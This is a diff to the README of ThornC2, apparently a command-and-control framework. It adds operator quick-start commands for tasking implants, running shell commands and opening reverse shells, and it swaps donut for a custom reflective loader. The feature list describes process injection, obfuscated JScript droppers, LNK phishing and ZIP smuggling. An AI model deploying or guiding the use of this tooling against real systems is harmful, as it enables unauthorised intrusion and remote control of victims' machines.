@@ -10,7 +10,7 @@ A modular command and control framework with a component-based payload pipeline,
 - **Multiple transport channels** — HTTP (WinHTTP, no reqwest/tokio) and DNS TXT; additional channels drop in without touching the core
 - **Multi-language implants and stations** — Rust (compiled, Windows x64), Python, PowerShell, Ruby
 - **AES-256-CBC encrypted comms** — station handles encrypt/decrypt; Thorn API speaks plaintext internally
-- **Shellcode delivery** — PE → shellcode via donut; PPID-spoofed process injection stager
+- **Shellcode delivery** — PE → shellcode via ThornLDR (custom reflective loader); PPID-spoofed process injection stager
 - **Phishing delivery** — LNK shortcut generation, obfuscated JScript dropper, ZIP smuggling (shellcode injected between file data and Central Directory)
 - **Extensible module system** — drop in a `manifest.js` + `TaskHandler.js` to add new task types; reload without restart
 - **TCP reverse shell** — interactive shell via station relay; no polling latency, PPID-spoofed implant connects back through the same host
@@ -75,6 +75,60 @@ Connect the CLI:
 ```bash
 python3 thorn.py
 thorn » config http://localhost:1337 <API_KEY>
+```
+
+---
+
+## Quick Start (Operator — CLI Only)
+
+If the C2 server is already running and you just need to connect as an operator, you only need Python.
+
+**Requirements:** Python 3.8+
+
+```bash
+git clone <repo>
+cd ThornC2
+pip install -r requirements.txt
+python3 thorn.py
+```
+
+Connect to the server:
+
+```
+thorn » config https://myc2domain.com <your-api-key>
+```
+
+Your admin gives you an API key via `useradd <you>` on their end. Once connected:
+
+```
+rats                          list active implants
+rats <imp_id>                 filter by implant ID
+rat <rat_id>                  select a rat to task
+task <rat_id> shell_exec      queue a task (tab-complete for module names)
+output <task_id>              retrieve task output
+tasks                         show pending/complete tasks for selected rat
+```
+
+Interact with a rat:
+
+```
+thorn » rat abc123
+thorn [abc123] » task abc123 shell_exec
+  command: whoami
+thorn [abc123] » output <task_id>
+```
+
+Open an interactive reverse shell (if the station is running and the implant supports TCP relay):
+
+```
+thorn » shell <station-host>:<relay-port>
+```
+
+View engagement log and export a report:
+
+```
+thorn » log
+thorn » report
 ```
 
 ---
@@ -149,14 +203,7 @@ Operators without a grant for a given implant ID cannot see, task, or delete its
 
 ## Building Payloads
 
-Rust implants and stagers target Windows x64. After cloning, initialise submodules and build donut:
-
-```bash
-git submodule update --init --recursive
-cd tools/donut && make && cd ../..
-```
-
-Then install the cross-compilation toolchain:
+Rust implants and stagers target Windows x64. Install the cross-compilation toolchain:
 
 ```bash
 curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh
@@ -165,13 +212,13 @@ rustup target add x86_64-pc-windows-gnu
 sudo apt install mingw-w64
 ```
 
-> **macOS:** `donut` is Linux-only. The build pipeline falls back to Docker automatically — install [Docker Desktop](https://www.docker.com/products/docker-desktop/) and `build implant` will use it without any extra steps.
+> **Cross-compilation:** ThornLDR is built from source using the same MinGW toolchain. No external tools or Docker required.
 
 From the CLI:
 
 ```
 build config          set AES key, IV, station URL, C2 URL, relay port, cover redirect, implant ID
-build all             assemble → compile → patch → donut
+build all             assemble → compile → patch → thornldr
 build stager          stager only
 build implant         implant only
 build jscript         obfuscated JScript dropper
